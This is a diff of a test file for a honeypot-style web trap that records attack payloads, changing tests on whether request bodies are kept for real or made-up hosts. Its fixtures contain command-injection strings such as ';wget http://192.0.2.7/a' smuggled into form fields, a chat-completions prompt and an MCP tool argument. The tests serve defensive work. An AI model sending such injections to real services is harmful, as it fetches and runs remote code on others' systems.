@@ -5,8 +5,6 @@ import assert from "node:assert/strict";
 import { gzipSync } from "node:zlib";
 import { DatabaseSync } from "node:sqlite";
 import { withLabyrinth } from "../src/index.js";
-import { applySite, bodySites } from "../src/sites-list.js";
-import { KEYS } from "../src/store.js";
 import { payloadOf } from "../src/cut.js";
 import { KINDS, kindIn } from "../src/attacks.js";
 import { CVES, explain } from "../src/explain.js";
@@ -202,60 +200,27 @@ test("a hit carries the number of its payload, and one payload is one row", asyn
   assert.equal(e.LABYRINTH_DB.db.prepare("SELECT count(*) AS n FROM payloads").get().n, 1);
 });
 
-test("on a real site what is sent to an attacked address is not read, on a made-up one it is", async () => {
-  forgetPayloads();
+test("what is sent to an attacked address is kept anywhere, to any address only on a made-up host", async () => {
   const body = "x=;wget http://192.0.2.7/a&colour=1";
   const real = env();
-  const uncopied = (request) => Object.assign(request, { clone: () => assert.fail("copied") });
-  await visit(uncopied(post("/goform/x", body)), real);
-  assert.doesNotMatch(JSON.stringify(await readPayloads(real)), /colour/);
-  forgetPayloads();
   const made = env({ LABYRINTH_COMPANY_HOSTS: "shop.example" });
-  await visit(post("/goform/x", body), made);
-  assert.match((await readPayloads(made))[0].text, /colour/);
+  for (const e of [real, made]) {
+    forgetPayloads();
+    await visit(post("/goform/x", body), e);
+    assert.match((await readPayloads(e))[0].text, /colour/);
+  }
   // There an attack sent to any address is one, and anything else gets the site's own 404.
   assert.equal((await visit(post("/some/page", body), made)).status, 500);
   assert.deepEqual(await visit(post("/some/page", "name=Alice"), made), { status: 404, text: "no" });
   // On a real site the same address is the site's own business.
+  const uncopied = (request) => Object.assign(request, { clone: () => assert.fail("copied") });
   assert.equal((await visit(uncopied(post("/some/page", body)), real)).status, 404);
   await visit(uncopied(post("/some/page", body, { "stripe-signature": "t=1" })), made);
 });
 
-test("on a real site nothing of what is sent is kept, not even at the traps that read it", async () => {
-  const sent = [
-    ["/wp-login.php", "log=;wget http://192.0.2.7/colour&pwd=x", { "content-type": "application/x-www-form-urlencoded" }],
-    ["/v1/chat/completions", JSON.stringify({ model: "colour", messages: [{ role: "user", content: ";wget http://192.0.2.7/colour" }] }), { "content-type": "application/json" }],
-    ["/mcp", JSON.stringify({ jsonrpc: "2.0", id: 1, method: "tools/call", params: { name: "colour", arguments: { cmd: ";wget http://192.0.2.7/colour" } } }), { "content-type": "application/json" }],
-    ["/api/generate", JSON.stringify({ model: "colour", prompt: ";wget http://192.0.2.7/colour" }), { "content-type": "application/json" }],
-  ];
-  const kept = async (more) => {
-    forgetPayloads();
-    const e = env(more);
-    for (const [path, body, headers] of sent) await visit(post(path, body, headers), e);
-    return readPayloads(e);
-  };
-  assert.deepEqual(await kept({}), []);
-  assert.ok((await kept({ LABYRINTH_COMPANY_HOSTS: "shop.example" })).length > 0);
-  // The address and the headers are kept there as anywhere.
+test("on a real site only what was trapped is read, cleaned, and nothing the site answers itself", async () => {
   forgetPayloads();
   const e = env();
-  await visit(post("/a.php?x=;wget+http://192.0.2.7/a", "colour=1"), e);
-  const [one] = await readPayloads(e);
-  assert.match(one.text, /wget/);
-  assert.doesNotMatch(JSON.stringify(one), /colour/);
-});
-
-test("where the owner wants it, what an attack contains is kept, and nothing the site answers itself is read", async () => {
-  const doc = applySite(null, { do: "bodies", host: "www.shop.example" }).doc;
-  assert.deepEqual([...bodySites(doc)], ["shop.example"]);
-  assert.deepEqual([...bodySites(applySite(doc, { do: "save", host: "shop.example", name: "A" }).doc)], ["shop.example"]);
-  assert.equal(bodySites(applySite(doc, { do: "nobodies", host: "shop.example" }).doc).size, 0);
-  assert.equal(bodySites({ v: 1, sites: [{ host: "shop.example", bodies: "yes" }] }).size, 0);
-  assert.equal(bodySites(applySite(null, { do: "minotaur", host: "shop.example" }).doc).size, 0, "a mode of its own");
-  forgetPayloads();
-  const kv = { get: async (key) => (key === KEYS.sites ? doc : null), put: async () => {} };
-  const e = env({ LABYRINTH_KV: kv });
-  await visit(ask("/.env", { headers: { "cf-connecting-ip": "203.0.113.9" } }), e);
   const attack = (more) => post("/goform/x", "x=;wget http://192.0.2.7/a&colour=1&password=hunter2secret", more);
   // Not what its own pages and webhooks send.
   await visit(attack({ origin: "https://shop.example" }), e);
